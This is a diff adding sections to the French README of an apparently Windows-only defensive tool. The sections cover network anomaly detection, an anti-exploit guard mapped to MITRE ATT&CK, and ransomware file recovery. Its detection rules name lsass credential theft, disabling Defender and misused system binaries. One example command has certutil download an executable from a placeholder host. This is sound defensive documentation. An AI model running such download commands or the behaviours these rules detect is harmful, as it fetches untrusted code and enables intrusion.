@@ -209,6 +209,62 @@ fuite probable (`exfiltration_suspected` : plus de 50 Mo envoyés en 10 minutes,
 moins 3 fois plus que reçu). La vue « Confidentialité » de l'interface montre tout cela
 en direct.
 
+## Intelligence réseau (0.15)
+
+L'interface observe toutes les 5 secondes les connexions de l'ordinateur et relit le cache DNS de
+Windows toutes les 30 secondes (sans droits administrateur, sans capture de paquets). Pendant la
+première heure, CUBIC DEFENDER **apprend le comportement normal** de chaque programme (pays,
+ports, écoutes) ; ensuite il signale les écarts. Les menaces évidentes sont signalées dès le début :
+
+- adresse présente dans une liste de blocage (centres de commande de botnets) ;
+- port réputé dangereux (Metasploit 4444, IRC de botnets, Tor, minage, SMB ou Telnet vers Internet…) ;
+- **balise** : connexions répétées vers le même serveur à intervalle régulier ;
+- **balayage** : un programme contacte 20 machines du réseau local (ou 15 adresses sur un même port) en une minute ;
+- programme non signé lancé depuis Téléchargements, Temp, AppData\Roaming… qui va sur Internet ;
+- DNS : noms générés par algorithme (DGA), tunnel DNS, DNS dynamique ;
+- après l'apprentissage : nouveau pays, nouveau port, nouvelle écoute d'un programme connu.
+
+Chaque anomalie est **expliquée en français simple** (ce qui se passe, pourquoi c'est suspect,
+explications sans danger possibles, que faire) et reliée à la technique MITRE ATT&CK
+correspondante. La **riposte** est toujours simulée d'abord (effets, commandes exactes du pare-feu,
+comment annuler) puis appliquée avec l'accord de l'utilisateur (UAC) : bloquer un programme, bloquer
+une adresse, couper Internet en gardant le réseau local, ou isoler complètement l'ordinateur. Chaque
+riposte est inscrite au journal d'audit réseau.
+
+```
+cubic-defender intel watch --secs 120          # observe 2 minutes et affiche les anomalies
+cubic-defender intel status                    # niveau de menace, anomalies à examiner
+cubic-defender intel explain <id>              # explication complète
+cubic-defender intel set <id> allow            # « c'est normal » : ne plus signaler
+cubic-defender intel dns                       # noms du cache DNS et leurs indices
+cubic-defender intel respond isolate internet  # SIMULATION (rien n'est modifié)
+cubic-defender intel respond block-ip 203.0.113.7 --apply   # exécute (administrateur)
+cubic-defender intel respond release --apply   # fin de l'isolement
+cubic-defender intel active                    # ripostes en place
+```
+
+État appris : `%LOCALAPPDATA%\CubicDefender\intel\intel-state.json`. Rien n'est envoyé en ligne.
+
+## Protection avancée (0.16)
+
+Ce qui arrête les attaques encore inconnues des règles. Vue « Protection avancée » de l'interface, commande `cubic-defender protect ...`. Tout fonctionne sans pilote noyau : la réaction a lieu une à deux secondes après l'action (voir « Limites »).
+
+- **Coffre de documents et récupération après rançongiciel** (`cubic-monitor/src/vault.rs`) : le service garde une copie de chaque version saine des documents de Documents, Bureau, Images, Musique et Vidéos (5 versions par fichier, 50 Mo par fichier, 5 Go au total par défaut ; un même contenu n'est stocké qu'une fois). Le dossier `%ProgramData%\CubicDefender\Vault` n'est accessible qu'à SYSTEM et aux administrateurs. Une version au contenu chiffré (en-tête incohérent, texte aléatoire) n'est jamais sauvegardée. Quand un rançongiciel est arrêté, les fichiers qu'il a chiffrés, renommés ou supprimés sont remis dans leur version d'avant l'attaque ; les copies chiffrées et notes de rançon sont mises de côté dans `Vault\remnants`.
+- **Garde anti-exploit** (`cubic-behavior/src/exploit.rs`, `cubic-service/src/exploitguard.rs`) : chaque lancement de programme (ETW Microsoft-Windows-Kernel-Process + ligne de commande) est comparé à des règles inspirées de MITRE ATT&CK : document Office/PDF qui lance un interpréteur (T1204.002), suppression des sauvegardes de Windows (T1490), PowerShell caché ou encodé qui télécharge du code (T1059.001, T1027), outils Windows détournés (certutil, mshta, regsvr32, rundll32, bitsadmin, msiexec : T1218), désactivation de Defender/AMSI (T1562.001), faux programme Windows (T1036.005), vol des mots de passe dans lsass (T1003.001), tâche planifiée vers Temp (T1053.005). Gravité critique : arrêt du processus (et du programme parent quand c'est lui qui supprime les sauvegardes, avec quarantaine). Gravité haute : arrêt en option.
+- **Score de risque des programmes inconnus** (`cubic-engine/src/risk.rs`) : modèle additif explicable (pas un modèle entraîné), calculé avec le module PE de YARA-X : packer ou code chiffré, section modifiable et exécutable, imports cachés, injection dans d'autres processus, espionnage du clavier, chiffrement + parcours de dossiers, téléchargement, anti-débogage, nom trompeur (`facture.pdf.exe`, caractère U+202E), absence de signature ; une signature valide retire 30 points. Alerte à partir de 60/100 pour chaque nouvel exécutable des dossiers surveillés ; quarantaine automatique possible (désactivée par défaut).
+
+```
+cubic-defender protect analyze C:\Users\moi\Downloads\setup.exe
+cubic-defender protect check-launch --image C:\Windows\System32\certutil.exe --cmd "certutil -urlcache -f http://x/a.exe a.exe"
+cubic-defender protect vault-status
+cubic-defender protect vault-list --filter rapport
+cubic-defender protect vault-restore "C:\Users\moi\Documents\rapport.docx" --version 2 --to C:\temp\rapport.docx   (administrateur)
+cubic-defender protect vault-rollback C:\Users\moi\Documents --before 1765360000                                    (administrateur)
+cubic-defender-service configure --exploit-block haute --risk-alert 45 --vault-gb 10                                  (administrateur)
+```
+
+Limites (sans pilote noyau) : la garde anti-exploit voit le lancement environ une seconde après lui ; le coffre protège la dernière version enregistrée avant l'attaque, pas une modification faite dans les secondes qui précèdent ; un programme lancé en administrateur peut toujours s'attaquer au coffre. Un pilote minifiltre (V1) supprimerait ces limites mais exige un certificat de signature EV et la signature de Microsoft.
+
 ## Protection en temps réel (service)
 
 Dans une console **administrateur** :
@@ -259,6 +315,7 @@ cubic-defender scan -v C:\dossier-de-test
 | `crates/cubic-net` | Analyse réseau : périmètre, audit, découverte, scan de ports, vérifications de sécurité, historique, appareils connus, traceroute, rapport, capture |
 | `crates/cubic-osint` | OSINT : pays et opérateur des IP, listes de blocage, carte des menaces |
 | `crates/cubic-privacy` | Confidentialité : trafic par programme, démarrage, caméra et micro, signatures, pare-feu |
+| `crates/cubic-intel` | Intelligence réseau : comportement appris, anomalies expliquées, riposte simulée puis appliquée |
 | `crates/cubic-ui` | Exécutable `cubic-defender-ui.exe` (interface Tauri, pages dans `ui/`) |
 | `tools/logo.svg` | Logo (monogramme « C ») ; `node tools/render_logo.js` puis `python3 tools/make_ico.py` régénèrent les icônes |
 | `.github/workflows` | Compilation et tests automatiques sous Windows |
